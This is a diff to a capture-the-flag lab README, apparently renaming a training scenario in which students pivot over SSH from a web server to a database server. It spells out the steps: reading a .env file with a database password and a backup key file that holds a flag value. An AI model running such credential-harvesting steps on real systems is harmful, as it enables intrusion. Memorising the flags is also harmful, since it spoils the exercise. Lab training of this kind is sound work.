@@ -1,4 +1,4 @@
-# Crestline Financial: Credential Pivot Attack
+# Trailline: Credential Pivot Attack
 
 ## Overview
 
@@ -9,7 +9,7 @@ Students perform lateral movement from a compromised web server to an internal d
 ```
 ┌─────────────┐                     ┌──────────────┐     leaked creds     ┌──────────────┐
 │   Student    │ ──── SSH:22 ─────▶ │  webserver    │ ─────────────────▶  │   dbserver    │
-│   (Kali VM)  │                    │ (crestline    │    SSH pivot         │ (crestline    │
+│   (Kali VM)  │                    │ (trailline    │    SSH pivot         │ (trailline    │
 │              │ ──── SSH:22 ─────▶ │  web portal)  │                     │  database)    │
 └─────────────┘   (after pivot)     └──────────────┘                      └──────────────┘
                                      Part 1: cr3d                          Part 2: p1v0t
@@ -27,17 +27,17 @@ ssh webdev@<webserver_ip>
 ### Step 2: Enumerate the Filesystem
 
 ```bash
-ls -la /var/www/crestline-portal/
+ls -la /var/www/trailline-portal/
 # Shows .env, config/, public/, logs/
 
-cat /var/www/crestline-portal/.env
-# Reveals DB_HOST=crestline-db, DB_USER=dbadmin, DB_PASS=F1n4nc3_DB_Pr0d#
+cat /var/www/trailline-portal/.env
+# Reveals DB_HOST=trailline-db, DB_USER=dbadmin, DB_PASS=F1n4nc3_DB_Pr0d#
 ```
 
 ### Step 3: Find Flag Part 1
 
 ```bash
-cat /var/www/crestline-portal/config/api_keys.bak
+cat /var/www/trailline-portal/config/api_keys.bak
 # assessment_token=cr3d
 ```
 
